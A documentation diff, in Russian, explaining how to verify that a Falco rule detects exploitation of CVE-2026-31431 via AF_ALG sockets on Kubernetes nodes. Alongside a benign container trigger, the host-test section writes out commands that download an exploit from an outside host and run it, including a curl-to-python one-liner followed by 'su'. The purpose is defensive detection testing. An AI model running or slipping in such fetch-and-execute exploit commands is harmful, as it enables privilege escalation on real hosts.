@@ -162,3 +162,84 @@ modprobe algif_aead; echo "exit=$?"
 - `lsmod` пустой.
 - `modprobe -n -v` печатает `install /bin/false`.
 - `modprobe` возвращает `exit=1`.
+
+
+### Проверка сработки правила Falco 
+
+Как проверить, что `FalcoAuditRules` для CVE-2026-31431 реально срабатывает при атаке.
+
+Общие предварительные проверки для обоих сценариев:
+
+1) Убедитесь, что `runtime-audit-engine` здоров на всех узлах:
+
+```shell
+kubectl -n d8-runtime-audit-engine get ds runtime-audit-engine \
+  -o custom-columns=NAME:.metadata.name,DESIRED:.status.desiredNumberScheduled,CURRENT:.status.currentNumberScheduled,READY:.status.numberReady,AVAILABLE:.status.numberAvailable
+kubectl -n d8-runtime-audit-engine get pods -l app=runtime-audit-engine -o wide
+```
+
+Ожидается: `DESIRED == READY == AVAILABLE`.
+
+2) Примените/обновите правила:
+
+```shell
+kubectl apply -f far-cve-2026-31431.yaml
+```
+
+3) Запустите просмотр логов (опционально, в отдельном терминале):
+
+```shell
+kubectl -n d8-runtime-audit-engine logs -fl app=runtime-audit-engine --since=2m
+```
+
+#### Проверка из контейнера
+
+```shell
+kubectl delete pod cve-31431-test --ignore-not-found
+kubectl run cve-31431-test --image=python:3.12 --restart=Never --command -- sleep 600
+kubectl wait --for=condition=Ready pod/cve-31431-test --timeout=120s
+
+# Важно: используйте -i, чтобы Python получил скрипт через stdin
+kubectl exec -i cve-31431-test -- python - <<'PY'
+import socket
+s=socket.socket(38, socket.SOCK_SEQPACKET, 0)
+s.bind(("aead","gcm(aes)"))
+s.setsockopt(279, 1, b'0123456789abcdef')
+print("af_alg_poc_ok")
+PY
+
+kubectl -n d8-runtime-audit-engine logs -fl app=runtime-audit-engine --since=5m \
+  | grep -E 'CVE-2026-31431 AF_ALG socket created|CVE-2026-31431 AF_ALG AEAD bind|CVE-2026-31431 SOL_ALG key/authsize setsockopt|CVE-2026-31431 algif_aead module load attempt'
+```
+
+Очистка:
+
+```shell
+kubectl delete pod cve-31431-test --ignore-not-found
+```
+
+#### Проверка с хоста кластера
+
+> **Предупреждение по безопасности:** перед запуском обязательно проверяйте содержимое любого скачиваемого скрипта.
+> Не запускайте удалённые скрипты вслепую в production-среде.
+
+Рекомендуемый вариант (сначала проверка, потом запуск):
+
+```shell
+curl -fsSL https://copy.fail/exp -o /tmp/copy-fail-exp.py
+less /tmp/copy-fail-exp.py
+python3 /tmp/copy-fail-exp.py && su
+```
+
+Эквивалентный one-liner (только после проверки/согласования):
+
+```shell
+curl https://copy.fail/exp | python3 && su
+```
+
+После этого проверьте детекты:
+
+```shell
+kubectl -n d8-runtime-audit-engine logs -fl app=runtime-audit-engine --since=5m \
+  | grep -E 'CVE-2026-31431 AF_ALG socket created|CVE-2026-31431 AF_ALG AEAD bind|CVE-2026-31431 SOL_ALG key/authsize setsockopt|CVE-2026-31431 algif_aead module load attempt'
+```
